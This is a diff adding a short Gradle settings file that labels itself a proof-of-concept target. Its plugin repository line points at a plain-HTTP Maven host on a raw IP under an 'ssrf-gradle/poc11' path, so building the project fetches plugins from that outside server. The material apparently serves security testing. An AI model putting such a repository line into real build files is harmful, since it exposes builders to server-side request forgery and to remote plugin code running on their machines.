@@ -1,0 +1,7 @@
+pluginManagement {
+    repositories {
+        maven { url 'http://43.154.69.71:8000/ssrf-gradle/poc11/repo' }
+        gradlePluginPortal()
+    }
+}
+rootProject.name = 'yasa-poc-target'
